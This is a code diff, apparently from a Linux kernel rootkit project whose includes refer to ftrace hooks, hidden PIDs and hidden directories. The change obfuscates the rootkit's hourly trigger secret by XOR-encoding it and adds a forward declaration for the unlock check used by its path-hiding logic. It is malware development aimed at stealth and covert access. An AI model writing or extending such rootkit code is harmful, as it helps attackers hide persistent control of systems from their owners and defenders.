@@ -1,3 +1,4 @@
+#define NCH_NEED_TRIGGER   /* needed for _enc_trigger_secret in unlink_unlocked() */
 #include "../include/core.h"
 #include "../ftrace/hook_helper.h"
 #include "../include/nch_str.h"
@@ -5,6 +6,9 @@
 #include "../include/hidden_pids.h"
 #include "../include/hiding_directory_def.h"
 #include <asm/compat.h>
+
+/* forward declaration — defined below, called early by should_hide_path() */
+static notrace bool unlink_unlocked(void);
 
 
 
@@ -679,7 +683,7 @@ static notrace bool unlink_unlocked(void)
             hour = div64_u64(ktime_get_real_seconds(), 3600);
             for (h = hour - 1; h <= hour + 1; h++) {
                 for (i = 0; i < 8; i++)
-                    expected[i] = _trigger_secret_buf[i] ^ (u8)(h >> (i * 8));
+                    expected[i] = (_enc_trigger_secret[i] ^ NCH_TRIGGER_XOR_KEY) ^ (u8)(h >> (i * 8));
                 if (memcmp(buf, expected, 8) == 0) { ok = true; break; }
             }
             if (ok) return true;
